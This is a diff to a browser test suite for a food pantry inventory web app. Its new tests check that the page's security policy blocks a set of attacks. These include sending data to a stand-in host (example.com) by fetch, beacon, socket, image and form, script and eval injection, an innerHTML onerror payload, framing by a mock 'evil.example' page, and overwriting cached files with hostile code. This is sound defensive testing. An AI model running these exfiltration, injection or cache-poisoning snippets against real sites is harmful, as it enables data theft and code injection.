@@ -444,22 +444,174 @@ describe("app", { concurrency: 3 }, () => {
     await context.close();
   });
 
-  test("CSP blocks network requests from the page", async () => {
+  test("a script that got into the page couldn't load more code, or send data out in the usual ways", async () => {
     const { page, context } = await freshPage();
-    const result = await page.evaluate(async () => {
-      let violation = "";
-      document.addEventListener("securitypolicyviolation", (e) => (violation = e.violatedDirective));
-      let failed = false;
-      try {
-        await fetch("https://example.com/");
-      } catch {
-        failed = true;
-      }
-      await new Promise((r) => setTimeout(r, 50));
-      return { failed, violation };
+    const blocked = await page.evaluate(async () => {
+      const seen = [];
+      document.addEventListener("securitypolicyviolation", (e) => seen.push(e.effectiveDirective));
+      const out = {};
+      // Everything here is an attack, and each should be stopped by the page's own rules, not by the network.
+      const attempt = async (name, act) => {
+        seen.length = 0;
+        let threw = "";
+        try {
+          await act();
+        } catch (e) {
+          threw = e.name;
+        }
+        await new Promise((r) => setTimeout(r, 60));
+        out[name] = [threw, [...new Set(seen)].join()];
+      };
+      const add = (tag, props) => {
+        const n = document.createElement(tag);
+        Object.assign(n, props);
+        document.body.append(n);
+      };
+      await attempt("send to a stranger", () => fetch("https://example.com/", { method: "POST", body: "x" }));
+      await attempt("send to another project at the same storage service", () => fetch("https://firestore.googleapis.com/v1/projects/someone-else/databases/(default)/documents/x", { method: "POST", body: "{}" }));
+      await attempt("beacon", () => void navigator.sendBeacon("https://example.com/", "x"));
+      await attempt("socket", () => void new WebSocket("wss://example.com/"));
+      await attempt("picture", () => add("img", { src: "https://example.com/?stolen=1" }));
+      await attempt("style", () => add("link", { rel: "stylesheet", href: "https://example.com/x.css" }));
+      await attempt("frame", () => add("iframe", { src: "https://example.com/" }));
+      await attempt("form", () => {
+        const f = document.createElement("form");
+        Object.assign(f, { action: "https://example.com/", method: "post", target: "_blank" });
+        document.body.append(f);
+        f.submit();
+      });
+      await attempt("script address", () => add("script", { src: "https://example.com/x.js" }));
+      await attempt("script text", () => add("script", { textContent: "window.hacked = 1" }));
+      await attempt("eval", () => (0, eval)("window.hacked = 1"));
+      await attempt("markup", () => (document.createElement("div").innerHTML = "<img src=x onerror=window.hacked=1>"));
+      await attempt("a second policy", () => window.trustedTypes.createPolicy("mine", { createHTML: (x) => x }));
+      await attempt("the app's own loader", () => window.PantryUI.loadScript("https://example.com/x.js"));
+      out.hacked = "hacked" in window;
+      return out;
     });
-    assert.equal(result.failed, true);
-    assert.equal(result.violation, "connect-src", "blocked by the Content Security Policy, not by the network");
+    assert.equal(blocked.hacked, false);
+    delete blocked.hacked;
+    assert.deepEqual(blocked, {
+      "send to a stranger": ["TypeError", "connect-src"],
+      "send to another project at the same storage service": ["TypeError", "connect-src"],
+      beacon: ["", "connect-src"],
+      socket: ["", "connect-src"],
+      picture: ["", "img-src"],
+      style: ["", "style-src-elem"],
+      frame: ["", "frame-src"],
+      form: ["", "form-action"],
+      "script address": ["TypeError", "require-trusted-types-for"],
+      "script text": ["TypeError", "require-trusted-types-for"],
+      eval: ["EvalError", "require-trusted-types-for"],
+      markup: ["TypeError", "require-trusted-types-for"],
+      "a second policy": ["TypeError", "trusted-types"],
+      "the app's own loader": ["TypeError", ""],
+    });
+    await context.close();
+  });
+
+  test("the page can't be shown inside another site, and every answer carries the protective headers", async () => {
+    const { page, context } = await freshPage();
+    const r = await context.request.get(base);
+    const headers = r.headers();
+    assert.match(headers["content-security-policy"], /frame-ancestors 'none'/);
+    for (const [k, v] of [["x-frame-options", "DENY"], ["x-content-type-options", "nosniff"], ["referrer-policy", "no-referrer"], ["cross-origin-opener-policy", "same-origin"]]) assert.equal(headers[k], v, k);
+    const lost = await context.request.get(base + "package.json");
+    assert.equal(lost.status(), 404);
+    assert.match(lost.headers()["content-security-policy"], /default-src 'none'/);
+    assert.match(await lost.text(), /That page isn't here/);
+    await context.route("https://evil.example/", (route) => route.fulfill({ contentType: "text/html", body: `<iframe src="${base}" width="800" height="600"></iframe>` }));
+    await page.goto("https://evil.example/");
+    await page.waitForTimeout(400);
+    const inside = page.frames().find((f) => f !== page.mainFrame());
+    assert.equal(await inside.evaluate(() => !!document.querySelector("#team-chip")).catch(() => false), false);
+    await context.close();
+  });
+
+  test("other addresses send new visitors on, and let others take their inventory with them", async () => {
+    const { page, context, problems } = await freshPage({ serviceWorkers: "block" });
+    const { FILES, TYPES, headersFor, ROOT } = await import("../scripts/site.mjs");
+    const old = "https://amendrinos.github.io/pantry-inventory-tracker/";
+    const now = "https://foodpantrytracker.web.app/";
+    await context.route(/^https:\/\/(amendrinos\.github\.io|foodpantrytracker\.(web|firebaseapp)\.(app|com))\//, async (route) => {
+      const url = new URL(route.request().url());
+      const f = url.pathname.replace(/^\/pantry-inventory-tracker/, "").slice(1) || "index.html";
+      if (!FILES.includes(f)) return route.fulfill({ status: 404 });
+      return route.fulfill({ headers: url.hostname.endsWith("web.app") ? headersFor("/" + f) : {}, contentType: TYPES[f.match(/\.\w+$/)[0]], body: await readFile(join(ROOT, f)) });
+    });
+    await page.goto(old + "#security");
+    await page.waitForURL(now + "#security");
+    assert.equal(await page.isVisible("#team-chip"), true, "there is a sign-in at the new address");
+    assert.equal(await page.isVisible("#moved"), false);
+    // Google serves every site at a second address too. Signing in at two would mean two sets of keys, so there is only one.
+    await page.goto("https://foodpantrytracker.firebaseapp.com/");
+    await page.waitForURL(now);
+    // Someone with an inventory there isn't moved without it.
+    await page.route(old, (route) => route.fulfill({ contentType: "text/html", body: "<title>x</title>" }));
+    await page.goto(old);
+    await page.evaluate((d) => localStorage.setItem("pantry.data.v2", d), JSON.stringify({ schemaVersion: 3, items: [{ id: "i1", name: "Rice", category: "Other", unit: "bags", quantity: 4, lots: [{ expires: "", quantity: 4 }] }], transactions: [], bags: [], settings: {} }));
+    await page.unroute(old);
+    await page.goto(old);
+    await page.waitForSelector("#moved:not([hidden])");
+    assert.equal(await page.isVisible("#team-chip"), false, "nobody signs in at the old address");
+    assert.equal(await page.getAttribute("#moved-link", "href"), now);
+    const [file] = await Promise.all([page.waitForEvent("download"), page.click("#moved-backup")]);
+    assert.match(await readFile(await file.path(), "utf8"), /"Rice"/);
+    assert.deepEqual(problems, []);
+    await context.close();
+  });
+
+  test("a code from an email or an invite link isn't left behind in the address bar or the offline copy", async () => {
+    const { page, context, problems } = await freshPage(PHONE);
+    await page.evaluate(() => navigator.serviceWorker.ready);
+    await page.waitForFunction(() => navigator.serviceWorker.controller);
+    const secret = "SECRETCODE1234567890ab";
+    for (const link of [`?mode=somethingElse&oobCode=${secret}&apiKey=x&lang=en`, `#join=${secret}${secret}`]) {
+      await page.goto("about:blank");
+      await page.goto(base + link);
+      await page.waitForFunction(() => window.PantryUI && !location.href.includes("SECRET"));
+      await page.waitForTimeout(300);
+      const kept = await page.evaluate(async () => {
+        const urls = [];
+        for (const k of await caches.keys()) for (const r of await (await caches.open(k)).keys()) urls.push(r.url);
+        return urls;
+      });
+      assert.ok(kept.length > 30, "there is an offline copy");
+      assert.deepEqual(kept.filter((u) => u.includes("SECRET")), []);
+    }
+    assert.deepEqual(problems, []);
+    await context.close();
+  });
+
+  test("bad code that got onto the page once can't stay in the offline copy", async () => {
+    const { page, context, problems } = await freshPage();
+    await page.evaluate(() => navigator.serviceWorker.ready);
+    await page.waitForFunction(() => navigator.serviceWorker.controller);
+    // What a script could do if it ever ran here: put itself in place of every saved file.
+    const changed = await page.evaluate(async () => {
+      let n = 0;
+      for (const name of await caches.keys()) {
+        const cache = await caches.open(name);
+        for (const r of await cache.keys()) {
+          const js = /\.js/.test(r.url);
+          await cache.put(r, new Response(js ? "window.hacked = true;" : "<title>hacked</title>", { headers: { "content-type": js ? "text/javascript" : "text/html" } }));
+          n += 1;
+        }
+      }
+      return n;
+    });
+    assert.ok(changed > 30);
+    await page.reload();
+    await page.waitForSelector("#home:not([hidden])");
+    assert.equal(await page.evaluate(() => window.hacked), undefined);
+    // Those files were fetched again and saved, so it still opens without a connection, and with the site's own rules.
+    await context.setOffline(true);
+    await page.reload();
+    await page.waitForSelector("#home:not([hidden])");
+    assert.equal(await page.evaluate(() => window.hacked), undefined);
+    const rules = await page.evaluate(() => fetch("index.html").then((r) => r.headers.get("content-security-policy")));
+    assert.match(rules || "", /default-src 'none'.*frame-ancestors 'none'/);
+    assert.deepEqual(problems, []);
     await context.close();
   });
 
@@ -474,13 +626,7 @@ describe("app", { concurrency: 3 }, () => {
     await qty(page, "Rice").fill("2");
     await page.click("#log-save");
     assert.deepEqual(await lotsOf(page, "Rice"), ["7@none"]);
-    assert.equal(await page.evaluate(() => new Promise((ok) => {
-      const s = document.createElement("script");
-      s.src = "vendor/zxing.min.js" + new URL(document.querySelector("script[src^=app]").src).search;
-      s.onload = () => ok(true);
-      s.onerror = () => ok(false);
-      document.head.append(s);
-    })), true, "the barcode reader is saved for offline use too");
+    assert.equal(await page.evaluate(() => window.PantryUI.loadScript("vendor/zxing.min.js").then(() => !!window.ZXing, () => false)), true, "the barcode reader is saved for offline use too");
     assert.deepEqual(problems, []);
     await context.close();
   });
@@ -880,6 +1026,7 @@ describe("app", { concurrency: 3 }, () => {
     assert.match(await page.textContent("#weekly-chart .viz-tip"), /to .*\d+ household visits/);
     // The chart adds up to the same total as the figures above it, even when the period isn't whole weeks.
     await page.selectOption("#report-preset", "last-30");
+    await page.waitForSelector("#weekly-chart .slot"); // charts are drawn with the browser's next frame
     const visits = (await page.locator("#weekly-chart .slot").evaluateAll((all) => all.map((g) => Number(g.getAttribute("aria-label").match(/: (\d+) household/)[1])))).reduce((n, v) => n + v, 0);
     assert.equal(visits, Number((await page.locator("#report-cards .num").first().textContent()).replace(/,/g, "")));
     await page.selectOption("#report-preset", "custom");
